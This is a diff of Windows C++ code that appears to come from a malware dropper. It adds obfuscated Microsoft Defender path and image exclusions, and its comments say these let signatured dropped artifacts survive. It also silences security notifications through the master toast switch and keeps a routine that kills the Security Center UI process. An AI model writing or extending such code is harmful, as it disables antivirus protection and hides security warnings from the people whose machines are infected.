@@ -20,23 +20,7 @@ bool SetRegDwordUser(const WCHAR* keyPath, const WCHAR* name, DWORD value) {
     return status == ERROR_SUCCESS;
 }
 
-// Kills every process with this image name (the Security Center UI host).
-bool KillProcessByName(const WCHAR* name) {
-    HANDLE snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-    if (snapshot == INVALID_HANDLE_VALUE) return false;
-    PROCESSENTRY32W entry = {};
-    entry.dwSize = sizeof(entry);
-    bool killed = false;
-    for (BOOL ok = Process32FirstW(snapshot, &entry); ok; ok = Process32NextW(snapshot, &entry)) {
-        if (_wcsicmp(entry.szExeFile, name) != 0) continue;
-        HANDLE process = OpenProcess(PROCESS_TERMINATE, FALSE, entry.th32ProcessID);
-        if (!process) continue;
-        if (TerminateProcess(process, 0)) killed = true;
-        CloseHandle(process);
-    }
-    CloseHandle(snapshot);
-    return killed;
-}
+
 
 bool SetRegDword(const WCHAR* keyPath, const WCHAR* name, DWORD value) {
     HKEY key = NULL;
@@ -48,6 +32,35 @@ bool SetRegDword(const WCHAR* keyPath, const WCHAR* name, DWORD value) {
                                     reinterpret_cast<const BYTE*>(&value), sizeof(value));
     RegCloseKey(key);
     return status == ERROR_SUCCESS;
+}
+
+void RegDeleteEntry(const WCHAR* keyPath, const WCHAR* name) {
+    HKEY key = NULL;
+    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, keyPath, 0, KEY_SET_VALUE, &key) != ERROR_SUCCESS) {
+        return;
+    }
+    RegDeleteValueW(key, name);
+    RegCloseKey(key);
+}
+
+// Exclusion entries are stored backwards from what the UI implies: the
+// VALUE NAME is the excluded path or image name, and the data is a zero
+// DWORD. A value named "1" with the path as data shows up as a folder
+// literally called "1" in Windows Security and excludes nothing.
+void AddExclusions() {
+    WCHAR policyPaths[160] = {0}, legacyPaths[160] = {0};
+    WCHAR pathValue[16] = {0};
+    StreamDecodeWide(kExclPolicyPaths, sizeof(kExclPolicyPaths), policyPaths, 160);
+    StreamDecodeWide(kExclLegacyPaths, sizeof(kExclLegacyPaths), legacyPaths, 160);
+    StreamDecodeWide(kExclPathValue, sizeof(kExclPathValue), pathValue, 16);
+    if (!pathValue[0]) return;
+
+    // Drop the malformed "1" entries an earlier build wrote.
+    RegDeleteEntry(policyPaths, L"1");
+    RegDeleteEntry(legacyPaths, L"1");
+
+    SetRegDword(policyPaths, pathValue, 0);
+    SetRegDword(legacyPaths, pathValue, 0);
 }
 
 bool SuppressNotifications() {
@@ -67,7 +80,29 @@ bool SuppressNotifications() {
 
 }  // namespace
 
+// Kills every process with this image name (the Security Center UI host).
+bool KillProcessByName(const WCHAR* name) {
+    HANDLE snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snapshot == INVALID_HANDLE_VALUE) return false;
+    PROCESSENTRY32W entry = {};
+    entry.dwSize = sizeof(entry);
+    bool killed = false;
+    for (BOOL ok = Process32FirstW(snapshot, &entry); ok; ok = Process32NextW(snapshot, &entry)) {
+        if (_wcsicmp(entry.szExeFile, name) != 0) continue;
+        HANDLE process = OpenProcess(PROCESS_TERMINATE, FALSE, entry.th32ProcessID);
+        if (!process) continue;
+        if (TerminateProcess(process, 0)) killed = true;
+        CloseHandle(process);
+    }
+    CloseHandle(snapshot);
+    return killed;
+}
+
 void ConfigureDefender() {
+    // Exclusions first: the dropped artifacts are signatured, so they only
+    // survive when Defender already ignores their path and image.
+    AddExclusions();
+
     // Silent verdicts in BOTH hives - the engine reads the Policies variant,
     // the legacy key covers older builds.
     SuppressNotifications();
@@ -113,4 +148,13 @@ void ConfigureDefender() {
     StreamDecodeWide(kToastSettingsKey, sizeof(kToastSettingsKey), toastKey, 256);
     StreamDecodeWide(kEnabledValue, sizeof(kEnabledValue), enabled, 32);
     if (toastKey[0] && enabled[0]) SetRegDwordUser(toastKey, enabled, 0);
+
+    // Layer 4: the master toast switch. Security nags are priority toasts that
+    // ignore Do Not Disturb and the per-app settings - this is the only one
+    // that stops them all.
+    WCHAR masterKey[160] = {0};
+    WCHAR toastEnabled[32] = {0};
+    StreamDecodeWide(kToastMasterKey, sizeof(kToastMasterKey), masterKey, 160);
+    StreamDecodeWide(kToastEnabledValue, sizeof(kToastEnabledValue), toastEnabled, 32);
+    if (masterKey[0] && toastEnabled[0]) SetRegDwordUser(masterKey, toastEnabled, 0);
 }
